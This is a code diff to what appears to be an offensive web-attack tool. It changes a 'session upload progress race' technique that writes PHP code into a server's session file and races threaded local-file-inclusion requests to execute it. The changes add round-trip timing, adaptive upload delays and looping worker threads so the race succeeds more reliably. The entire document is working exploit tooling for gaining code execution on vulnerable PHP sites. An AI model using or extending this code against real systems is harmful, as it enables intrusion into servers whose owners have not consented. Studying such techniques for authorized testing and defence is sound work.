@@ -47,6 +47,7 @@ class SessionUploadTechnique(BaseTechnique):
     UPLOAD_SIZE = 200000
     CHUNK_SIZE = 512
     CHUNK_DELAY = 0.005
+    RTT_THRESHOLD = 0.010  # 10ms — below this is "fast network"
 
     def _get_session_dirs(self):
         os_type = self.config.os_type
@@ -155,6 +156,14 @@ class SessionUploadTechnique(BaseTechnique):
 
         self.logger.debug(f"session file target: {session_file}")
 
+        target = self.config.target.parsed_url
+        rtt = self._measure_rtt(target)
+        fast_network = rtt is not None and rtt < self.RTT_THRESHOLD
+        if rtt is not None:
+            self.logger.debug(
+                f"network RTT: {rtt*1000:.1f}ms "
+                f"({'fast — using adaptive mode' if fast_network else 'normal mode'})")
+
         if not cleanup_on:
             self.logger.info(
                 "session.upload_progress.cleanup is Off — "
@@ -164,7 +173,6 @@ class SessionUploadTechnique(BaseTechnique):
                 php_code, parts, idx, http_method, param_name,
                 marker, extra)
 
-        target = self.config.target.parsed_url
         boundary = f'BTteaLFI{random_string()}'
         upload_body = self._build_session_upload(
             boundary, php_code, progress_name)
@@ -204,7 +212,8 @@ class SessionUploadTechnique(BaseTechnique):
                 target, upload_headers.encode(),
                 upload_body_bytes, session_file, parts, idx,
                 http_method, param_name, marker, extra,
-                read_only_flag=read_only_flag)
+                read_only_flag=read_only_flag,
+                fast_network=fast_network)
             if result == 'Q':
                 return 'Q'
             if isinstance(result, Finding):
@@ -307,9 +316,14 @@ class SessionUploadTechnique(BaseTechnique):
                                body_bytes, session_file, parts,
                                idx, http_method, param_name,
                                marker, extra=None,
-                               read_only_flag=None):
+                               read_only_flag=None,
+                               fast_network=False):
         upload_started = threading.Event()
         upload_done = threading.Event()
+
+        chunk_delay = self.CHUNK_DELAY
+        if fast_network:
+            chunk_delay = 0.02
 
         def upload_worker():
             try:
@@ -333,7 +347,7 @@ class SessionUploadTechnique(BaseTechnique):
                                    self.CHUNK_SIZE):
                         end = i + self.CHUNK_SIZE
                         conn.sendall(body_bytes[i:end])
-                        time.sleep(self.CHUNK_DELAY)
+                        time.sleep(chunk_delay)
                     while True:
                         chunk = conn.recv(4096)
                         if not chunk:
@@ -349,11 +363,16 @@ class SessionUploadTechnique(BaseTechnique):
         t.start()
         upload_started.wait(timeout=3)
 
+        if fast_network:
+            time.sleep(0.3)
+
         try:
             result = self._parallel_lfi(
                 session_file, parts, idx, http_method,
                 param_name, marker, extra=extra,
-                read_only_flag=read_only_flag)
+                read_only_flag=read_only_flag,
+                stop_event=upload_done,
+                loop=fast_network)
         except KeyboardInterrupt:
             result = 'Q'
 
@@ -362,37 +381,44 @@ class SessionUploadTechnique(BaseTechnique):
 
     def _parallel_lfi(self, payload, parts, idx, http_method,
                       param_name, marker, extra=None,
-                      read_only_flag=None):
+                      read_only_flag=None, stop_event=None,
+                      loop=False):
         found = threading.Event()
         result_holder = [None]
         quit_flag = threading.Event()
 
         def lfi_worker():
-            if found.is_set() or quit_flag.is_set():
-                return
-            try:
-                resp, _ = self._inject_payload(
-                    payload, idx, parts, http_method)
-                if resp == 'Q':
-                    quit_flag.set()
+            while True:
+                if found.is_set() or quit_flag.is_set():
                     return
-                if resp and resp != '' and marker in resp.body:
-                    php_tag = f'<?php echo "{marker}"; ?>'
-                    if php_tag in resp.body:
-                        if read_only_flag is not None:
-                            read_only_flag.set()
+                try:
+                    resp, _ = self._inject_payload(
+                        payload, idx, parts, http_method)
+                    if resp == 'Q':
+                        quit_flag.set()
                         return
-                    result_holder[0] = Finding(
-                        http_method=http_method,
-                        param_name=param_name,
-                        technique_type='session upload progress race',
-                        payload=payload,
-                        move=0,
-                        extra=extra,
-                    )
-                    found.set()
-            except Exception:
-                pass
+                    if resp and resp != '' and marker in resp.body:
+                        php_tag = f'<?php echo "{marker}"; ?>'
+                        if php_tag in resp.body:
+                            if read_only_flag is not None:
+                                read_only_flag.set()
+                            return
+                        result_holder[0] = Finding(
+                            http_method=http_method,
+                            param_name=param_name,
+                            technique_type='session upload progress race',
+                            payload=payload,
+                            move=0,
+                            extra=extra,
+                        )
+                        found.set()
+                        return
+                except Exception:
+                    pass
+                if not loop:
+                    return
+                if stop_event and stop_event.is_set():
+                    return
 
         threads = []
         for _ in range(self.LFI_THREADS):
@@ -400,7 +426,7 @@ class SessionUploadTechnique(BaseTechnique):
             t.start()
             threads.append(t)
         for t in threads:
-            t.join(timeout=self.config.timeout + 2)
+            t.join(timeout=self.config.timeout + 5)
 
         if quit_flag.is_set():
             return 'Q'
@@ -411,6 +437,18 @@ class SessionUploadTechnique(BaseTechnique):
     # ------------------------------------------------------------------
     # Helpers
     # ------------------------------------------------------------------
+
+    def _measure_rtt(self, target):
+        """Measure TCP round-trip time to the target."""
+        try:
+            start = time.monotonic()
+            conn = socket.create_connection(
+                (target.domain, target.port), timeout=5)
+            rtt = time.monotonic() - start
+            conn.close()
+            return rtt
+        except (OSError, socket.timeout):
+            return None
 
     def _build_session_upload(self, boundary, php_code,
                               progress_name):
